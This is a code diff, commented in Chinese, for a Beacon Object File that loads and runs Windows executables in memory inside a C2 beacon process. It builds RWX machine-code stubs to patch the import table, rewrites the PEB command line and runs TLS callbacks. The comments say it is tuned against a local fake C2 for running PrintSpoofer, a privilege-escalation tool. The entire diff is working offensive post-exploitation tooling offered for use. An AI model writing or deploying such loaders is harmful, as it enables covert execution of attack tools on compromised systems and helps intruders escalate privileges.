@@ -34,6 +34,9 @@ DECLSPEC_IMPORT void  BeaconPrintf(int type, const char* fmt, ...);
 #define CALLBACK_ERROR  0x0d
 
 DECLSPEC_IMPORT LPVOID  WINAPI KERNEL32$VirtualAlloc(LPVOID, SIZE_T, DWORD, DWORD);
+DECLSPEC_IMPORT HANDLE  WINAPI KERNEL32$CreateFileA(LPCSTR, DWORD, DWORD, LPSECURITY_ATTRIBUTES, DWORD, DWORD, HANDLE);
+DECLSPEC_IMPORT DWORD   WINAPI KERNEL32$GetEnvironmentVariableA(LPCSTR, LPSTR, DWORD);
+DECLSPEC_IMPORT BOOL    WINAPI KERNEL32$SetStdHandle(DWORD, HANDLE);
 DECLSPEC_IMPORT HMODULE WINAPI KERNEL32$LoadLibraryA(LPCSTR);
 DECLSPEC_IMPORT FARPROC WINAPI KERNEL32$GetProcAddress(HMODULE, LPCSTR);
 DECLSPEC_IMPORT HANDLE  WINAPI KERNEL32$CreateThread(LPSECURITY_ATTRIBUTES, SIZE_T, LPTHREAD_START_ROUTINE, LPVOID, DWORD, LPDWORD);
@@ -67,6 +70,35 @@ static wchar_t* WINAPI GetCommandLineWStub(void) { return g_cmdW ? g_cmdW : L"";
 
 // EXE 里 exit() 会调 ExitProcess —— 在信标进程里那会把整个 beacon 干掉。
 // 把导入表里的 ExitProcess 指到本桩，改成 ExitThread：只结束我们开的那个线程。
+/* 这些桩必须放在**不属于 BOF 映像**的内存里：信标在 go() 返回后会释放 BOF 的代码内存，
+   如果 EXE 的 IAT 还指着 BOF 里的函数，它一调 GetCommandLine 就崩（本地假 C2 实测）。
+   所以用 VirtualAlloc 单独开一小段，写死几条机器码。 */
+static BYTE* g_exitStub = NULL;
+static BYTE* MakeRetStub(void* val)
+{
+    BYTE* p = (BYTE*)KERNEL32$VirtualAlloc(NULL, 16, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+    if (!p) return NULL;
+    p[0] = 0x48; p[1] = 0xB8;                       /* mov rax, imm64 */
+    *(unsigned long long*)(p + 2) = (unsigned long long)val;
+    p[10] = 0xC3;                                   /* ret */
+    return p;
+}
+static BYTE* MakeExitStub(void)
+{
+    if (g_exitStub) return g_exitStub;
+    HMODULE hk = KERNEL32$LoadLibraryA("kernel32.dll");
+    void* pExitThread = (void*)KERNEL32$GetProcAddress(hk, "ExitThread");
+    if (!pExitThread) return NULL;
+    BYTE* p = (BYTE*)KERNEL32$VirtualAlloc(NULL, 16, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+    if (!p) return NULL;
+    p[0] = 0x48; p[1] = 0xB8;                       /* mov rax, imm64 */
+    *(unsigned long long*)(p + 2) = (unsigned long long)pExitThread;
+    p[10] = 0x31; p[11] = 0xC9;                     /* xor ecx, ecx */
+    p[12] = 0xFF; p[13] = 0xE0;                     /* jmp rax */
+    g_exitStub = p;
+    return p;
+}
+
 static void ExitProcessStub(unsigned int code)
 {
     (void)code;
@@ -168,51 +200,6 @@ void go(char* args, int len)
         }
     }
 
-    // 3) 导入表：解析并修正 IAT（ExitProcess 打桩）
-    int fixed = 0, failed = 0;
-    DWORD impRva = dir[IMAGE_DIRECTORY_ENTRY_IMPORT].VirtualAddress;
-    if (impRva) {
-        IMAGE_IMPORT_DESCRIPTOR* imp = (IMAGE_IMPORT_DESCRIPTOR*)(base + impRva);
-        while (imp->Name) {
-            const char* dllname = (const char*)(base + imp->Name);
-            HMODULE h = KERNEL32$LoadLibraryA(dllname);
-            if (!h) { failed++; imp++; continue; }
-            ULONG_PTR* thunk = (ULONG_PTR*)(base + (imp->FirstThunk ? imp->FirstThunk : imp->OriginalFirstThunk));
-            ULONG_PTR* names = imp->OriginalFirstThunk ? (ULONG_PTR*)(base + imp->OriginalFirstThunk) : thunk;
-            for (unsigned i = 0; names[i]; i++) {
-                if (names[i] & (ULONG_PTR)~(ULONG_PTR)0x7FFFFFFF) {
-                    // 按序号导入
-                    thunk[i] = (ULONG_PTR)KERNEL32$GetProcAddress(h, (LPCSTR)(names[i] & 0xFFFF));
-                } else {
-                    const char* fname = (const char*)(base + (names[i] & 0x7FFFFFFF) + 2);
-                    if (eqstr(fname, "GetCommandLineA") && wcmd)
-                        thunk[i] = (ULONG_PTR)GetCommandLineAStub;
-                    else if (eqstr(fname, "GetCommandLineW") && wcmd)
-                        thunk[i] = (ULONG_PTR)GetCommandLineWStub;
-                    else if (eqstr(fname, "ExitProcess"))
-                        thunk[i] = (ULONG_PTR)ExitProcessStub;
-                    else
-                        thunk[i] = (ULONG_PTR)KERNEL32$GetProcAddress(h, fname);
-                }
-                if (thunk[i]) fixed++; else failed++;
-            }
-            imp++;
-        }
-    }
-
-    // 4) TLS 回调（若有）
-    DWORD tlsRva = dir[IMAGE_DIRECTORY_ENTRY_TLS].VirtualAddress;
-    if (tlsRva) {
-        IMAGE_TLS_DIRECTORY* tls = (IMAGE_TLS_DIRECTORY*)(base + tlsRva);
-        if (tls->AddressOfCallBacks) {
-            ULONGLONG* cb = (ULONGLONG*)tls->AddressOfCallBacks;
-            for (int i = 0; cb[i] && i < 8; i++) {
-                typedef void (WINAPI *pfnTls)(PVOID, DWORD, PVOID);
-                ((pfnTls)cb[i])((PVOID)base, DLL_PROCESS_ATTACH, NULL);
-            }
-        }
-    }
-
     // 5) 准备命令行缓冲（GetCommandLineA/W 的桩会返回它们）；PEB 的改写只是附带的
     if (wcmd && wlen > 2) {
         g_cmdW = (wchar_t*)KERNEL32$VirtualAlloc(NULL, wlen + 16, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
@@ -235,9 +222,19 @@ void go(char* args, int len)
 #endif
         BYTE* pp = *(BYTE**)(peb + 0x20);            // PEB->ProcessParameters
         USTR* cl = (USTR*)(pp + (sizeof(void*) == 8 ? 0x70 : 0x40));
-        cl->Buffer = (PWSTR)wcmd;
-        cl->Length = (USHORT)(wlen - 2);
-        cl->MaximumLength = (USHORT)wlen;
+        /* 注意：必须指向我们自己的副本 g_cmdW，不能指向 BOF 的参数内存——
+           go() 返回后 beacon 会释放那块内存，PrintSpoofer 线程随后读命令行就是垃圾。
+           本地假 C2 实测：host 宿主里能跑通，信标里失败，就是这条。 */
+        if (g_cmdW) {
+            int gl = 0; while (g_cmdW[gl]) gl++;
+            cl->Buffer = g_cmdW;
+            cl->Length = (USHORT)(gl * 2);
+            cl->MaximumLength = (USHORT)((gl + 1) * 2);
+        } else {
+            cl->Buffer = (PWSTR)wcmd;
+            cl->Length = (USHORT)(wlen - 2);
+            cl->MaximumLength = (USHORT)wlen;
+        }
         *(BYTE**)(peb + (sizeof(void*) == 8 ? 0x10 : 0x08)) = base;   // PEB->ImageBaseAddress
         /* 实测：GetCommandLineW 返回进程启动时缓存的缓冲，改 PEB 的指针/长度无效。
            所以把它指向的那块内存**原地覆盖**成我们的命令行（放得下才覆盖，否则截断）。 */
@@ -260,6 +257,68 @@ void go(char* args, int len)
           } }
 
         BeaconPrintf(CALLBACK_OUTPUT, "pe_run: cmdline patched (%d bytes)\n", wlen);
+    }
+
+    // 3) 导入表：解析并修正 IAT（ExitProcess 打桩）
+    int fixed = 0, failed = 0;
+    DWORD impRva = dir[IMAGE_DIRECTORY_ENTRY_IMPORT].VirtualAddress;
+    if (impRva) {
+        IMAGE_IMPORT_DESCRIPTOR* imp = (IMAGE_IMPORT_DESCRIPTOR*)(base + impRva);
+        while (imp->Name) {
+            const char* dllname = (const char*)(base + imp->Name);
+            HMODULE h = KERNEL32$LoadLibraryA(dllname);
+            if (!h) { failed++; imp++; continue; }
+            ULONG_PTR* thunk = (ULONG_PTR*)(base + (imp->FirstThunk ? imp->FirstThunk : imp->OriginalFirstThunk));
+            ULONG_PTR* names = imp->OriginalFirstThunk ? (ULONG_PTR*)(base + imp->OriginalFirstThunk) : thunk;
+            for (unsigned i = 0; names[i]; i++) {
+                if (names[i] & (ULONG_PTR)~(ULONG_PTR)0x7FFFFFFF) {
+                    // 按序号导入
+                    thunk[i] = (ULONG_PTR)KERNEL32$GetProcAddress(h, (LPCSTR)(names[i] & 0xFFFF));
+                } else {
+                    const char* fname = (const char*)(base + (names[i] & 0x7FFFFFFF) + 2);
+                    if (eqstr(fname, "GetCommandLineA") && g_cmdA)
+                        thunk[i] = (ULONG_PTR)MakeRetStub(g_cmdA);
+                    else if (eqstr(fname, "GetCommandLineW") && g_cmdW)
+                        thunk[i] = (ULONG_PTR)MakeRetStub(g_cmdW);
+                    else if (eqstr(fname, "ExitProcess"))
+                        thunk[i] = (ULONG_PTR)MakeExitStub();
+                    else
+                        thunk[i] = (ULONG_PTR)KERNEL32$GetProcAddress(h, fname);
+                }
+                if (thunk[i]) fixed++; else failed++;
+            }
+            imp++;
+        }
+    }
+
+    // 4) TLS 回调（若有）
+    DWORD tlsRva = dir[IMAGE_DIRECTORY_ENTRY_TLS].VirtualAddress;
+    if (tlsRva) {
+        IMAGE_TLS_DIRECTORY* tls = (IMAGE_TLS_DIRECTORY*)(base + tlsRva);
+        if (tls->AddressOfCallBacks) {
+            ULONGLONG* cb = (ULONGLONG*)tls->AddressOfCallBacks;
+            for (int i = 0; cb[i] && i < 8; i++) {
+                typedef void (WINAPI *pfnTls)(PVOID, DWORD, PVOID);
+                ((pfnTls)cb[i])((PVOID)base, DLL_PROCESS_ATTACH, NULL);
+            }
+        }
+    }
+
+    /* 诊断：把 stdout/stderr 重定向到 %TEMP%\\perun_out.txt，方便看被加载 EXE 的输出 */
+    {
+        char tmp[260]; DWORD tn = KERNEL32$GetEnvironmentVariableA("TEMP", tmp, sizeof(tmp));
+        if (tn > 0 && tn + 24 < sizeof(tmp)) {
+            int k = 0; while (tmp[k]) k++;
+            const char* suf = "\\perun_out.txt";
+            for (int j = 0; suf[j]; j++) tmp[k++] = suf[j];
+            tmp[k] = 0;
+            HANDLE hf = KERNEL32$CreateFileA(tmp, GENERIC_WRITE, FILE_SHARE_READ | FILE_SHARE_WRITE,
+                                            NULL, CREATE_ALWAYS, 0, NULL);
+            if (hf != INVALID_HANDLE_VALUE) {
+                KERNEL32$SetStdHandle(STD_OUTPUT_HANDLE, hf);
+                KERNEL32$SetStdHandle(STD_ERROR_HANDLE, hf);
+            }
+        }
     }
 
     // 6) 起线程跑入口点
